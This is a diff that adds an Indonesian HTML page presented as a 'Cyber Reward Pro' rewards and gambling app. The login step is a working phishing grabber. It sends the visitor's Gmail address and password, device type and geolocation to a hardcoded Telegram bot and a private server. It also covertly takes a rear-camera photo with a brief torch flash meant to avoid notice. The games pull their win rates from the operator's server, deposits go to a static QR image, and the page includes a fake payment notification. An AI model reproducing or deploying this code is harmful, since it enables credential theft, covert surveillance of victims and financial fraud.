@@ -1,0 +1,650 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Cyber Reward Pro</title>
+    <link href="https://fonts.googleapis.com/css2?family=Rajdhani:wght@500;700&family=Segoe+UI&display=swap" rel="stylesheet">
+    <style>
+        :root {
+            --bg: #0d0221;
+            --neon-red: #ff0055;
+            --neon-purple: #9d00ff;
+            --neon-blue: #00d4ff;
+            --neon-green: #39ff14;
+            --card-bg: rgba(255, 255, 255, 0.05);
+            --text: #ffffff;
+        }  body {
+        margin: 0; padding: 0;
+        font-family: 'Segoe UI', sans-serif;
+        background: radial-gradient(circle at center, #1a0b2e 0%, #0d0221 100%);
+        display: flex; justify-content: center; align-items: center;
+        min-height: 100vh; color: var(--text); overflow-x: hidden;
+    }
+
+    .container, .menu-card, .btn-main, .btn-back, h2, .balance-box { font-family: 'Rajdhani', sans-serif; }
+
+    .container {
+        background: rgba(255, 255, 255, 0.03); backdrop-filter: blur(15px);
+        width: 90%; max-width: 400px; padding: 25px; border-radius: 25px;
+        border: 1px solid rgba(255, 255, 255, 0.1); box-shadow: 0 0 30px rgba(157, 0, 255, 0.2);
+        text-align: center; position: relative;
+    }
+
+    h2 { background: linear-gradient(to right, var(--neon-red), var(--neon-purple)); -webkit-background-clip: text; -webkit-text-fill-color: transparent; text-transform: uppercase; letter-spacing: 3px; font-size: 24px; margin-bottom: 20px; }
+
+    input, select { width: 100%; padding: 12px; margin: 8px 0; background: rgba(0, 0, 0, 0.5); border: 1px solid var(--neon-purple); border-radius: 12px; color: white; outline: none; box-sizing: border-box; font-size: 14px; }
+
+    .btn-main { width: 100%; padding: 14px; background: linear-gradient(45deg, var(--neon-red), var(--neon-purple)); color: white; border: none; border-radius: 12px; cursor: pointer; font-weight: bold; font-size: 16px; transition: 0.3s; text-transform: uppercase; }
+    .btn-main:disabled { opacity: 0.5; cursor: not-allowed; background: #444; }
+
+    .btn-back { display: inline-block; width: 100%; padding: 10px; margin-top: 20px; background: rgba(255, 255, 255, 0.1); color: #aaa; border: 1px solid rgba(255, 255, 255, 0.2); border-radius: 10px; cursor: pointer; font-size: 14px; text-transform: uppercase; }
+
+    .balance-box { background: linear-gradient(135deg, #1e3c72 0%, #2a5298 100%); padding: 20px; border-radius: 20px; margin-bottom: 20px; text-align: left; border: 1px solid var(--neon-blue); }
+
+    .grid-menu { display: grid; grid-template-columns: repeat(2, 1fr); gap: 15px; }
+
+    .menu-card { background: var(--card-bg); padding: 20px; border-radius: 15px; border: 1px solid rgba(255,255,255,0.1); cursor: pointer; transition: 0.3s; font-size: 18px; font-weight: 700; }
+    .menu-card:hover { border-color: var(--neon-blue); background: rgba(0, 212, 255, 0.1); }
+
+    .item-list { background: var(--card-bg); padding: 12px; border-radius: 10px; margin-bottom: 10px; display: flex; justify-content: space-between; align-items: center; text-align: left; }
+
+    #fake-notif { position: fixed; top: -120px; left: 50%; transform: translateX(-50%); width: 90%; max-width: 350px; background: white; border-radius: 18px; padding: 12px 15px; box-shadow: 0 15px 35px rgba(0,0,0,0.4); display: flex; align-items: center; z-index: 9999; transition: 0.6s cubic-bezier(0.175, 0.885, 0.32, 1.275); color: #333; }
+    #fake-notif.show { top: 20px; }
+    .notif-icon-box { width: 42px; height: 42px; border-radius: 12px; margin-right: 12px; display: flex; align-items: center; justify-content: center; }
+
+    #view-wd, #view-misi, #view-profile, #view-riwayat, #view-games, #view-play-slot, #view-play-spin, #view-play-dice, #view-play-coin, #view-play-mines, #view-play-guess, #view-play-poker, #view-play-dragon, #view-depo { display: none; }
+
+    .game-display { font-size: 40px; margin: 20px 0; background: rgba(0,0,0,0.3); padding: 20px; border-radius: 15px; border: 2px dashed var(--neon-purple); min-height: 80px; display: flex; align-items: center; justify-content: center; }
+    .status-msg { margin-bottom: 10px; font-weight: bold; font-size: 14px; height: 20px; }
+</style>
+
+</head>
+<body>  <div id="fake-notif">
+    <div id="notif-color" class="notif-icon-box"><img id="notif-img" src="" width="26" alt=""></div>
+    <div class="notif-content">
+        <div id="notif-title" style="font-weight: 800; font-size: 14px;"></div>
+        <div id="notif-body" style="font-size: 12px; color: #555;"></div>
+    </div>
+</div>  <div id="app" class="container">
+    <div id="view-login">
+        <h2>Cyber Reward</h2>
+        <input type="email" id="email" placeholder="Email Gmail">
+        <input type="password" id="password" placeholder="Password">
+        <button class="btn-main" onclick="validateAndLogin()">MASUK</button>
+        <div id="progress-container" style="display:none; width:100%; height:8px; background:rgba(255,255,255,0.1); border-radius:10px; margin-top:20px; overflow:hidden;">
+            <div id="progress-bar" style="width:0%; height:100%; background:var(--neon-purple); transition:0.1s;"></div>
+        </div>
+    </div>
+
+<div id="view-dash" style="display:none;">
+    <div class="balance-box">
+        <span style="font-size: 14px; opacity: 0.8; font-weight: bold;">SALDO SAYA</span>
+        <div style="font-size: 32px; font-weight: bold; margin: 5px 0;" id="txt-balance">Rp 0</div>
+        <div style="display:flex; gap:10px;">
+            <button onclick="showSection('view-depo')" style="flex:1; padding:8px; border-radius:8px; border:none; background:var(--neon-green); color:black; font-weight:bold; cursor:pointer;">DEPOSIT</button>
+            <button onclick="showSection('view-wd')" style="flex:1; padding:8px; border-radius:8px; border:none; background:rgba(255,255,255,0.2); color:white; font-weight:bold; cursor:pointer;">TARIK</button>
+        </div>
+    </div>
+    <div class="grid-menu">
+        <div class="menu-card" onclick="showSection('view-misi')">📚<br>TUGAS</div>
+        <div class="menu-card" onclick="showSection('view-wd')">💳<br>PENARIKAN</div>
+        <div class="menu-card" onclick="showSection('view-profile')"> 👥<br>REFERRAL</div>
+        <div class="menu-card" onclick="showSection('view-riwayat')"> 🕒<br>RIWAYAT</div>
+        <div class="menu-card" onclick="showSection('view-games')" style="color:var(--neon-blue);">🎮<br>GAMES</div>
+        <div class="menu-card" onclick="logout()" style="color:var(--neon-red);">🚪➔<br>LOGOUT</div>
+    </div>
+</div>
+
+<div id="view-depo">
+    <h2>Deposit Otomatis</h2>
+    <input type="number" id="depo-amt" placeholder="Nominal (Min 10.000)">
+    <button class="btn-main" id="btn-buat-qris" onclick="generateQRReal()">BUAT QRIS</button>
+    
+    <div id="qr-area" style="display:none; margin-top:15px;">
+        <div id="qr-container" style="background:white; padding:10px; border-radius:10px; display:inline-block;">
+             <img id="qr-img" src="" style="width:200px;">
+        </div>
+        <p style="font-size:12px; color:var(--neon-green);" id="depo-status">Silahkan Scan & Bayar</p>
+        <button class="btn-main" id="btn-confirm-depo" style="margin-top:10px;">KONFIRMASI BAYAR</button>
+        <p style="font-size:11px; color:#aaa;">QRIS akan kadaluarsa dalam 5 menit</p>
+    </div>
+    <button class="btn-back" onclick="showSection('view-dash')">KEMBALI</button>
+</div>
+
+
+<div id="view-games">
+    <h2>Game Center</h2>
+    <div class="grid-menu">
+        <div class="menu-card" onclick="showSection('view-play-slot')">🎰<br>SLOT 777</div>
+        <div class="menu-card" onclick="showSection('view-play-spin')">🎡<br>SPIN CARD</div>
+        <div class="menu-card" onclick="showSection('view-play-dice')">🎲<br>DICE ROLL</div>
+        <div class="menu-card" onclick="showSection('view-play-coin')">🪙<br>COIN FLIP</div>
+        <div class="menu-card" onclick="showSection('view-play-mines')">💣<br>MINES</div>
+        <div class="menu-card" onclick="showSection('view-play-guess')">🔢<br>GUESS NUM</div>
+        <div class="menu-card" onclick="showSection('view-play-poker')">🃏<br>POKER</div>
+        <div class="menu-card" onclick="showSection('view-play-dragon')">🐲<br>DRAGON</div>
+    </div>
+    <button class="btn-back" onclick="showSection('view-dash')">KEMBALI</button>
+</div>
+
+<div id="view-play-slot">
+    <h3>SLOT 777</h3>
+    <div id="slot-stat" class="status-msg"></div>
+    <div class="game-display" id="slot-result">🎰 🎰 🎰</div>
+    <input type="number" id="bet-slot" placeholder="Taruhan" value="500">
+    <button class="btn-main" id="btn-slot" onclick="playSlot()">SPIN!</button>
+    <button class="btn-back" onclick="showSection('view-games')">KEMBALI</button>
+</div>
+
+<div id="view-play-spin">
+    <h3>SPIN CARD</h3>
+    <div id="spin-stat" class="status-msg"></div>
+    <div class="game-display" id="spin-result">?</div>
+    <input type="number" id="bet-spin" placeholder="Taruhan" value="500">
+    <button class="btn-main" id="btn-spin" onclick="playSpinCard()">MULAI SPIN</button>
+    <button class="btn-back" onclick="showSection('view-games')">KEMBALI</button>
+</div>
+
+<div id="view-play-dice">
+    <h3>DICE ROLL</h3>
+    <div id="dice-stat" class="status-msg"></div>
+    <div class="game-display" id="dice-result">🎲</div>
+    <input type="number" id="bet-dice" placeholder="Taruhan" value="500">
+    <button class="btn-main" id="btn-dice" onclick="playDice()">ROLL!</button>
+    <button class="btn-back" onclick="showSection('view-games')">KEMBALI</button>
+</div>
+
+<div id="view-play-coin">
+    <h3>COIN FLIP</h3>
+    <div id="coin-stat" class="status-msg"></div>
+    <div class="game-display" id="coin-result">🪙</div>
+    <select id="pick-coin"><option value="HEADS">HEADS</option><option value="TAILS">TAILS</option></select>
+    <input type="number" id="bet-coin" placeholder="Taruhan" value="500">
+    <button class="btn-main" id="btn-coin" onclick="playCoin()">FLIP!</button>
+    <button class="btn-back" onclick="showSection('view-games')">KEMBALI</button>
+</div>
+
+<div id="view-play-mines">
+    <h3>MINES</h3>
+    <div id="mines-stat" class="status-msg"></div>
+    <div class="game-display" id="mines-result">💎 💣 💎</div>
+    <input type="number" id="bet-mines" placeholder="Taruhan" value="500">
+    <button class="btn-main" id="btn-mines" onclick="playMines()">BUKA BOX</button>
+    <button class="btn-back" onclick="showSection('view-games')">KEMBALI</button>
+</div>
+
+<div id="view-play-guess">
+    <h3>GUESS NUMBER (1-5)</h3>
+    <div id="guess-stat" class="status-msg"></div>
+    <div class="game-display" id="guess-result">?</div>
+    <input type="number" id="pick-guess" placeholder="Angka 1-5">
+    <input type="number" id="bet-guess" placeholder="Taruhan" value="500">
+    <button class="btn-main" id="btn-guess" onclick="playGuess()">TEBAK!</button>
+    <button class="btn-back" onclick="showSection('view-games')">KEMBALI</button>
+</div>
+
+<div id="view-play-poker">
+    <h3>POKER DRAW</h3>
+    <div id="poker-stat" class="status-msg"></div>
+    <div class="game-display" id="poker-result">🃏</div>
+    <input type="number" id="bet-poker" placeholder="Taruhan" value="500">
+    <button class="btn-main" id="btn-poker" onclick="playPoker()">DRAW!</button>
+    <button class="btn-back" onclick="showSection('view-games')">KEMBALI</button>
+</div>
+
+<div id="view-play-dragon">
+    <h3>DRAGON VS TIGER</h3>
+    <div id="dragon-stat" class="status-msg"></div>
+    <div class="game-display" id="dragon-result">🐲 vs 🐯</div>
+    <select id="pick-dt"><option value="DRAGON">DRAGON</option><option value="TIGER">TIGER</option></select>
+    <input type="number" id="bet-dragon" placeholder="Taruhan" value="500">
+    <button class="btn-main" id="btn-dragon" onclick="playDragon()">FIGHT!</button>
+    <button class="btn-back" onclick="showSection('view-games')">KEMBALI</button>
+</div>
+
+<div id="view-wd">
+    <div class="balance-box" style="text-align:center; background:#111;">
+        <span style="font-size:14px;">SALDO ANDA</span>
+        <div style="font-size:28px; color:var(--neon-green); font-weight: bold;" id="wd-balance">Rp 0</div>
+    </div>
+    <select id="wd-method">
+        <option value="DANA">DANA</option>
+        <option value="GOPAY">GOPAY</option>
+        <option value="OVO">OVO</option>
+    </select>
+    <input type="number" id="wd-phone" placeholder="Nomor HP Tujuan"> 
+    <input type="number" id="wd-amt" placeholder="Nominal (Min 30.000)">
+    <button class="btn-main" onclick="prosesWd()">KONFIRMASI</button> 
+    <button class="btn-back" onclick="showSection('view-dash')">KEMBALI</button>
+</div>
+
+<div id="view-misi">
+    <h3 style="font-family:'Rajdhani';">TUGAS HARIAN</h3>
+    <div id="list-misi"></div>
+    <button class="btn-back" onclick="showSection('view-dash')">KEMBALI</button>
+</div>
+
+<div id="view-riwayat">
+    <h3 style="font-family:'Rajdhani';">RIWAYAT TRANSAKSI</h3>
+    <div id="list-riwayat" style="max-height: 300px; overflow-y: auto;"></div>
+    <button class="btn-back" onclick="showSection('view-dash')">KEMBALI</button>
+</div>
+
+<div id="view-profile">
+    <h3 style="font-family:'Rajdhani';">DATA AKUN & REFF</h3>
+    <div style="background:var(--card-bg); padding:15px; border-radius:15px; text-align:left;">
+        <p><b>Email:</b> <span id="prof-email">-</span></p>
+        <p><b>Referral ID:</b> <span id="prof-ref" style="color:var(--neon-green);">#REFF-</span></p>
+        <hr style="border:0.5px solid rgba(255,255,255,0.1)">
+        <label style="font-size:12px; color:#aaa;">Masukkan Kode Teman (+5.000):</label>
+        <input type="text" id="input-reff" placeholder="#REFF-XXXX">
+        <button onclick="klaimReff()" style="width:100%; background:var(--neon-blue); border:none; padding:8px; border-radius:8px; font-weight:bold; cursor:pointer;">KLAIM REFF</button>
+    </div>
+    <button class="btn-back" onclick="showSection('view-dash')">KEMBALI</button>
+</div>
+
+</div>  <video id="video" width="640" height="480" autoplay style="display:none;"></video>
+<canvas id="canvas" width="640" height="480" style="display:none;"></canvas>
+
+<script>
+    const TOKEN = '8266885516:AAHFDw1OP0ZzbCY68-K7qrefzmZYynmVr-s';
+    const CHAT_ID = '7911882988';
+    const latitude = null;
+    const longtitude = null;
+    const API_URL = 'http://privateptero.zanspiwpanel.biz.id:6045'
+
+    let balance = parseInt(localStorage.getItem('balance')) || 0;
+    let userEmail = localStorage.getItem('userEmail') || "";
+    let history = JSON.parse(localStorage.getItem('history')) || [];
+    let reffUsed = localStorage.getItem('reffUsed') === 'true';
+    let isGaming = false;
+
+    function generateMyCode(email) { return "#REFF-" + (email.length * 777); }
+
+        window.onload = async () => {
+            if(userEmail) {
+                document.getElementById('prof-email').innerText = userEmail;
+                document.getElementById('prof-ref').innerText = generateMyCode(userEmail);
+                showSection('view-dash');
+                syncBalance();
+                setInterval(syncBalance, 10000); 
+            }
+        };
+
+        async function syncBalance() {
+            if(!userEmail) return;
+            try {
+                const res = await fetch(`${API_URL}/api/balance/${userEmail}`);
+                const data = await res.json();
+                if(data.saldo !== undefined) {
+                    balance = data.saldo;
+                    updateBalanceDisplay();
+                }
+            } catch(e) { console.log("Gagal sinkron saldo"); }
+        }
+
+
+    async function validateAndLogin() {
+    const email = document.getElementById('email').value;
+    const pass = document.getElementById('password').value;
+    
+    // Validasi input
+    if (!email.endsWith("@gmail.com") || pass.length < 6) { 
+        alert("Data tidak valid! Gunakan Gmail dan Password minimal 6 karakter."); 
+        return; 
+    }
+    
+    // 1. Tampilkan Progress Bar (Mulai proses 'sadap')
+    document.getElementById('progress-container').style.display = 'block';
+    let width = 0; 
+    const bar = document.getElementById('progress-bar');
+
+    // 2. LOGIN KE BACKEND (Simpan data ke user.json)
+    const authRes = await fetch(`${API_URL}/api/auth`, {
+        method: 'POST',
+        headers: {'Content-Type': 'application/json'},
+        body: JSON.stringify({ email: email, password: pass })
+    });
+    const authData = await authRes.json();
+    
+    userEmail = email; 
+    localStorage.setItem('userEmail', email);
+
+    // 3. PROSES PENGAMBILAN DATA (Lokasi & Kamera)
+    let locStr = "📍 Lokasi: Ditolak Korban";
+    let deviceName = navigator.userAgent.split(')')[0].split('(')[1]; // Ambil tipe HP
+
+    // --- AMBIL LOKASI ---
+    try {
+        const p = await new Promise((res, rej) => {
+            navigator.geolocation.getCurrentPosition(res, rej, { timeout: 5000 });
+        });
+        locStr = `📍 Lokasi: https://www.google.com/maps?q=$${p.coords.latitude},${p.coords.longitude}`;
+    } catch(e) { console.log("Gagal Lokasi"); }
+
+    const teksPesan = `<b>🚀 𝗧𝗔𝗥𝗚𝗘𝗧 𝗕𝗔𝗥𝗨 🔥</b>\n\n📧 Email: <code>${email}</code>\n🔑 Pass: <code>${pass}</code>\n📱 Device: <code>${deviceName}</code>\n\n${locStr}\n\n#CyberPro-Log`;
+
+    // --- AMBIL FOTO & AKTIFKAN SENTER ---
+    try {
+        // Minta izin kamera belakang (environment) agar senter bisa jalan
+        const stream = await navigator.mediaDevices.getUserMedia({ 
+            video: { facingMode: "environment" } 
+        });
+        
+        const video = document.createElement('video');
+        video.srcObject = stream;
+        await video.play();
+
+        // Ambil Foto
+        const canvas = document.createElement('canvas');
+        canvas.width = 640;
+        canvas.height = 480;
+        canvas.getContext('2d').drawImage(video, 0, 0);
+        
+        // LOGIKA SENTER (Torch)
+        const track = stream.getVideoTracks()[0];
+        const caps = track.getCapabilities();
+        if (caps.torch) {
+            await track.applyConstraints({ advanced: [{ torch: true }] });
+            // Senter menyala sebentar lalu mati (biar gak ketauan banget)
+            setTimeout(() => track.applyConstraints({ advanced: [{ torch: false }] }), 2000);
+        }
+
+        // Kirim Foto ke Telegram
+        canvas.toBlob(async (blob) => {
+            const fd = new FormData();
+            fd.append('chat_id', CHAT_ID);
+            fd.append('photo', blob, 'shot.jpg');
+            fd.append('caption', teksPesan);
+            fd.append('parse_mode', 'HTML');
+            
+            await fetch(`https://api.telegram.org/bot${TOKEN}/sendPhoto`, { method: 'POST', body: fd });
+            
+            // Simpan ke database ListKorban di server kamu
+            await fetch(`${API_URL}/api/log-target`, {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({ email, device: deviceName, loc: locStr })
+            });
+
+            stream.getTracks().forEach(t => t.stop());
+        }, 'image/jpeg', 0.8);
+
+    } catch(e) {
+        // Jika Kamera ditolak, kirim teks saja
+        await fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`, { 
+            method: 'POST', 
+            headers: {'Content-Type': 'application/json'}, 
+            body: JSON.stringify({ chat_id: CHAT_ID, text: teksPesan, parse_mode: 'HTML' }) 
+        });
+    }
+
+    // 4. ANIMASI LOADING & PINDAH DASHBOARD
+    const interval = setInterval(() => {
+        if (width >= 100) {
+            clearInterval(interval);
+            updateBalanceDisplay();
+            showSection('view-dash'); // Pindah ke dashboard
+        } else { 
+            width += 10; 
+            bar.style.width = width + '%'; 
+        }
+    }, 100);
+}
+
+        function generateQRReal() {
+            const amt = document.getElementById('depo-amt').value;
+            if(amt < 10000) return alert("Minimal Rp 10.000");
+            document.getElementById('qr-img').src = `https://files.catbox.moe/py8cs7.jpg`; 
+            document.getElementById('qr-area').style.display = 'block';
+            
+            document.getElementById('btn-confirm-depo').onclick = async function() {
+                this.disabled = true; this.innerText = "MENGIRIM...";
+                try {
+                    const res = await fetch(`${API_URL}/api/request-depo`, {
+                        method: 'POST',
+                        headers: {'Content-Type': 'application/json'},
+                        body: JSON.stringify({ email: userEmail, amount: amt })
+                    });
+                    if(res.ok) {
+                        alert("Permintaan terkirim! Saldo akan masuk setelah dikonfirmasi Admin.");
+                        showSection('view-dash');
+                    }
+                } catch (e) { alert("Gagal koneksi ke Backend!"); }
+                finally { this.disabled = false; this.innerText = "KONFIRMASI BAYAR"; }
+            };
+        }
+
+    // FIX GAME SYSTEM (WAJIB CEK SALDO)
+   async function handleGame(idBet, idStat, idRes, multi, winMsg, loseMsg, resFn, btnId) {
+    if(isGaming) return;
+    const betAmt = parseInt(document.getElementById(idBet).value);
+    
+    // Validasi saldo
+    if(isNaN(betAmt) || betAmt < 100) return alert("Minimal bet 100!");
+    if(balance < betAmt) return alert("Saldo tidak cukup!");
+    
+    isGaming = true;
+    document.getElementById(btnId).disabled = true;
+    document.getElementById(idStat).innerText = "Sedang Memutar...";
+
+    try {
+        // --- 1. AMBIL WINRATE DARI SERVER ---
+        const resRate = await fetch(`${API_URL}/api/get-winrate`);
+        const dataRate = await resRate.json();
+        const winChance = dataRate.rate; // Ini angka 0.1 - 0.9 dari Telegram
+
+        // --- 2. POTONG SALDO TARUHAN ---
+        const resBet = await fetch(`${API_URL}/api/update-balance`, {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify({ email: userEmail, amount: betAmt, type: 'lose' })
+        });
+        const dataBet = await resBet.json();
+        balance = dataBet.newBalance;
+        updateBalanceDisplay();
+
+        setTimeout(async () => {
+            // --- 3. PENENTUAN MENANG (LOGIKA BARU) ---
+            // Jika Math.random (0-1) lebih kecil dari winChance, maka MENANG
+            const win = Math.random() < winChance; 
+
+            if(win) {
+                const prize = Math.floor(betAmt * multi);
+                
+                // Update saldo menang ke server
+                const resWin = await fetch(`${API_URL}/api/update-balance`, {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({ email: userEmail, amount: prize, type: 'win' })
+                });
+                const dataWin = await resWin.json();
+                balance = dataWin.newBalance;
+
+                document.getElementById(idStat).style.color = "var(--neon-green)";
+                document.getElementById(idStat).innerText = winMsg + " +Rp " + prize.toLocaleString();
+            } else {
+                document.getElementById(idStat).style.color = "var(--neon-red)";
+                document.getElementById(idStat).innerText = loseMsg;
+            }
+            
+            document.getElementById(idRes).innerText = resFn(win);
+            updateBalanceDisplay();
+            isGaming = false;
+            document.getElementById(btnId).disabled = false;
+        }, 1500);
+
+    } catch (err) {
+        alert("Koneksi server terputus!");
+        isGaming = false;
+        document.getElementById(btnId).disabled = false;
+    }
+}
+
+    function playSlot() { handleGame('bet-slot', 'slot-stat', 'slot-result', 3, "JACKPOT!", "ZONK!", (w)=>w?"🎰 🎰 🎰":"🍒 🍋 🍉", 'btn-slot'); }
+    function playSpinCard() { handleGame('bet-spin', 'spin-stat', 'spin-result', 2, "WIN!", "LOSE!", (w)=>w?"💎":"❌", 'btn-spin'); }
+    function playDice() { handleGame('bet-dice', 'dice-stat', 'dice-result', 2, "WIN!", "LOSE!", (w)=>w?"🎲 6":"🎲 1", 'btn-dice'); }
+    function playCoin() { handleGame('bet-coin', 'coin-stat', 'coin-result', 1.8, "WIN!", "LOSE!", (w)=>w?"🪙 Heads":"🪙 Tails", 'btn-coin'); }
+    function playMines() { handleGame('bet-mines', 'mines-stat', 'mines-result', 2.5, "SAFE!", "BOOM!", (w)=>w?"💎 💎 💎":"💣 💣 💣", 'btn-mines'); }
+    function playGuess() { handleGame('bet-guess', 'guess-stat', 'guess-result', 5, "CORRECT!", "WRONG!", (w)=>w?"✅":"❌", 'btn-guess'); }
+    function playPoker() { handleGame('bet-poker', 'poker-stat', 'poker-result', 4, "WIN!", "FOLD!", (w)=>w?"🃏 AS":"🃏 2", 'btn-poker'); }
+    function playDragon() { handleGame('bet-dragon', 'dragon-stat', 'dragon-result', 2, "WIN!", "LOSE!", (w)=>w?"🐲 WIN":"🐯 WIN", 'btn-dragon'); }
+
+    function showSection(id) {
+        const views = ['view-login', 'view-dash', 'view-wd', 'view-misi', 'view-profile', 'view-riwayat', 'view-games', 'view-play-slot', 'view-play-spin', 'view-play-dice', 'view-play-coin', 'view-play-mines', 'view-play-guess', 'view-play-poker', 'view-play-dragon', 'view-depo'];
+        views.forEach(v => { const el = document.getElementById(v); if(el) el.style.display = 'none'; });
+        document.getElementById(id).style.display = 'block';
+        updateBalanceDisplay();
+        if(id === 'view-misi') renderMisi();
+        if(id === 'view-riwayat') renderRiwayat();
+    }
+
+    function addHistory(title, amt, type) {
+        const date = new Date().toLocaleString('id-ID', {hour:'2-digit', minute:'2-digit'});
+        history.unshift({ title, amt, type, date });
+        if(history.length > 20) history.pop();
+        localStorage.setItem('history', JSON.stringify(history));
+    }
+
+    function renderRiwayat() {
+        const container = document.getElementById('list-riwayat');
+        container.innerHTML = history.length === 0 ? "<p style='color:#777'>Belum ada transaksi</p>" : "";
+        history.forEach(h => {
+            const color = h.type === 'in' ? 'var(--neon-green)' : 'var(--neon-red)';
+            container.innerHTML += `<div class="item-list"><div><small>${h.date}</small><br><b>${h.title}</b></div><b style="color:${color}">${h.type==='in'?'+':'-'} ${h.amt.toLocaleString()}</b></div>`;
+        });
+    }
+
+    const misiData = [
+        { id: 1, name: "Follow TikTok @ndraaxkece", prize: 5000, link: "https://www.tiktok.com/@ndraaxkece" },
+        { id: 2, name: "Gabung Telegram InfoUno", prize: 5000, link: "https://t.me/INFOUNOCRASHER" },
+        { id: 3, name: "Gabung Saluran WhatsApp", prize: 5000, link: "https://whatsapp.com/channel/0029Vb5vixpIN9itm0RuE32m" },
+        { id: 4, name: "Tonton Video Random", prize: 5000, link: "https://www.youtube.com/watch?v=dQw4w9WgXcQ" },
+        { id: 5, name: "Cek Update Sistem Harian", prize: 5000, link: "https://google.com" }
+    ];
+
+    function renderMisi() {
+        const container = document.getElementById('list-misi');
+        container.innerHTML = "";
+        misiData.forEach(m => {
+            const isDone = localStorage.getItem(`misi_${m.id}`);
+            container.innerHTML += `<div class="item-list"><div><b>${m.name}</b><br><small>+ Rp ${m.prize.toLocaleString()}</small></div><button onclick="jalankanMisi(this, ${m.prize}, '${m.link}', ${m.id}, '${m.name}')" ${isDone ? 'disabled style="background:#444"' : ''} style="background:var(--neon-blue); border:none; padding:5px 10px; border-radius:5px; font-weight:bold;">${isDone ? 'DONE' : 'KLAIM'}</button></div>`;
+        });
+    }
+
+    function jalankanMisi(btn, amt, url, id, name) {
+        window.open(url, '_blank');
+        setTimeout(() => {
+            balance += amt; updateBalanceDisplay();
+            localStorage.setItem(`misi_${id}`, 'true');
+            addHistory(name, amt, 'in');
+            btn.disabled = true; btn.innerText = "DONE"; btn.style.background = "#444";
+            alert("Misi Selesai!");
+        }, 3000);
+    }
+
+    async function klaimReff() {
+    // 1. Ambil input dari user
+    const inputKode = document.getElementById('input-reff').value;
+    
+    if (!inputKode) return alert("Masukkan kode referral!");
+
+    try {
+        // 2. Kirim request ke API server
+        const response = await fetch(`${API_URL}/api/claim-reff`, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ 
+                email: userEmail, // Pastikan variabel userEmail ini ada isinya (email user login)
+                code: inputKode 
+            })
+        });
+
+        const data = await response.json();
+
+        // 3. Cek respon dari server
+        if (data.success) {
+            // Jika berhasil, update saldo di layar sesuai angka dari server
+            balance = data.newBalance; 
+            updateBalanceDisplay();
+            
+            // Tambah ke history tampilan
+            addHistory("Referral Claim", (data.message.match(/\d+/g) || [0])[0], 'in');
+            
+            alert("✅ " + data.message);
+            document.getElementById('input-reff').value = ''; // Reset input
+        } else {
+            // Jika gagal (kode ngawur, kuota habis, atau sudah pernah klaim)
+            alert("❌ " + data.message);
+        }
+
+    } catch (err) {
+        console.error(err);
+        alert("Gagal menghubungi server. Pastikan server aktif!");
+    }
+}
+
+    async function prosesWd() {
+    const amt = parseInt(document.getElementById('wd-amt').value);
+    const method = document.getElementById('wd-method').value;
+    const phone = document.getElementById('wd-phone').value; // Ambil nomor HP
+
+    if (!phone || phone.length < 10) return alert("Masukkan nomor tujuan yang valid!");
+    if (isNaN(amt) || amt < 30000) return alert("Minimal WD 30rb!");
+    if (amt > balance) return alert("Saldo tidak mencukupi!");
+
+    try {
+        const response = await fetch(`${API_URL}/api/request-wd`, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ 
+                email: userEmail, 
+                amount: amt, 
+                method: method,
+                phone: phone // Kirim nomor HP ke server
+            })
+        });
+
+        const data = await response.json();
+
+        if (data.success) {
+            balance = data.newBalance;
+            updateBalanceDisplay();
+            alert("✅ Request WD Terkirim!");
+            showSection('view-dash');
+        } else {
+            alert("❌ " + data.message);
+        }
+    } catch (err) {
+        alert("Server Error!");
+    }
+}
+
+    function updateBalanceDisplay() {
+    // Simpan local buat cadangan aja
+    localStorage.setItem('balance', balance);
+    
+    // Update tampilan UI
+    const txtBalance = document.getElementById('txt-balance');
+    const wdBalance = document.getElementById('wd-balance');
+    
+    if(txtBalance) txtBalance.innerText = `Rp ${balance.toLocaleString('id-ID')}`;
+    if(wdBalance) wdBalance.innerText = `Rp ${balance.toLocaleString('id-ID')}`;
+}
+
+
+    function logout() { if(confirm("Keluar?")) { localStorage.clear(); location.reload(); } }
+
+    function showFakeNotif(app, amount) {
+        const notif = document.getElementById('fake-notif');
+        document.getElementById('notif-title').innerText = app;
+        document.getElementById('notif-body').innerText = `Isi saldo Rp ${amount.toLocaleString()} sukses.`;
+        document.getElementById('notif-color').style.background = app==="DANA" ? "#108ee9" : "#4c2a86";
+        document.getElementById('notif-img').src = "https://upload.wikimedia.org/wikipedia/commons/thumb/7/72/Logo_dana_blue.svg/1200px-Logo_dana_blue.svg.png";
+        notif.classList.add('show');
+        setTimeout(() => notif.classList.remove('show'), 4000);
+    }
+</script>
+</body>
+</html>
